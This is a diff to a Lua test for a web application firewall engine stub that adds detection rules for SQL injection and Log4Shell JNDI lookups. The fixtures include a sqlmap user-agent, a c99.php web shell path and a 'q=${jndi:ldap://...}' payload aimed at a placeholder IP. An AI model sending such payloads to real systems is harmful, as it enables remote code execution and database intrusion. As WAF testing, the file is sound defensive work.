@@ -98,7 +98,12 @@ do
   local sqlmap = { ua = "sqlmap/1.8.2#stable (https://sqlmap.org)" }
   local shell  = { uri = "/wp-content/uploads/c99.php" }
   dofile("scripts/tests/waf_engine_stub.lua").says(function(e)
-    return { e.uri == shell.uri and { 413, "PATH", "c99.php" } or e.headers["user-agent"] == sqlmap.ua and { 201, "UA_SQLMAP" } or nil }
+    local out = {}
+    if e.uri == shell.uri then out[1] = { 413, "PATH", "c99.php" } end
+    if e.headers["user-agent"] == sqlmap.ua then out[#out + 1] = { 201, "UA_SQLMAP" } end
+    if e.query:find("UNION%20SELECT", 1, true) then out[#out + 1] = { 301, "SQLI" } end
+    if e.query:find("${jndi:", 1, true) then out[#out + 1] = { 328, "JNDI" } end
+    return out
   end)
   local log4j  = { args = "q=${jndi:ldap://198.51.100.9/a}" }
 
